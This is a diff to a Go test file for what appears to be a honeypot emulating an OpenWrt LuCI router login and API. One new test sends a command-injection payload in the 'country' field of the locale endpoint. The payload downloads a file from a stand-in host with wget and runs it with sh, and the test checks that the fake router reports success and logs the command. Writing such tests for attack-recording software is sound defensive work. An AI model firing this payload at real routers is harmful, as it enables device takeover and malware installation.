@@ -20,8 +20,10 @@ func TestRespond(t *testing.T) {
 		ran                      []string
 	}{
 		{http.MethodGet, "/", "", "cgi-bin/luci/", http.StatusOK, nil},
+		{http.MethodGet, "/luci-static/bootstrap/cascade.css", "", ".cbi-map", http.StatusOK, nil},
 		{http.MethodGet, "/cgi-bin/luci", "", "Authorization Required", http.StatusForbidden, nil},
 		{http.MethodPost, "/cgi-bin/luci/", "luci_username=admin&luci_password=x", "Invalid username", http.StatusForbidden, []string{"luci-login admin"}},
+		{http.MethodGet, "/cgi-bin/luci/;stok=/locale?form=country", "", `"result":true`, http.StatusOK, []string{"openwrt-luci-locale root"}},
 		{http.MethodGet, "/.env", "", "Not Found", http.StatusNotFound, nil},
 	} {
 		ran = nil
@@ -67,5 +69,23 @@ func TestWebAPIAwkInjection(t *testing.T) {
 	r = httptest.NewRequest(http.MethodPost, "/cgi-bin/webapi", strings.NewReader(body))
 	if w := (App{}).Respond(r, []byte(body), nil); w.Status != http.StatusOK {
 		t.Errorf("local call = %d", w.Status)
+	}
+}
+
+func TestLocaleCommandInjection(t *testing.T) {
+	var cmds []string
+	run := func(method, user, cmd string) (string, string) {
+		cmds = append(cmds, method+"|"+user+"|"+cmd)
+		return "", ""
+	}
+	body := "operation=write&country=$(cd /tmp; wget http://198.51.100.9/m -O m; sh m)"
+	r := httptest.NewRequest(http.MethodPost, "/cgi-bin/luci/;stok=/locale?form=country", strings.NewReader(body))
+	r.Header.Set("Content-Type", "application/x-www-form-urlencoded")
+	w := App{Hostname: "OpenWrt"}.Respond(r, []byte(body), run)
+	if w.Status != http.StatusOK || !strings.Contains(string(w.Body), `"result":true`) {
+		t.Fatalf("response = %d %q", w.Status, w.Body)
+	}
+	if want := "openwrt-luci-locale|root|cd /tmp; wget http://198.51.100.9/m -O m; sh m"; len(cmds) != 1 || cmds[0] != want {
+		t.Errorf("cmds = %q, want %q", cmds, want)
 	}
 }
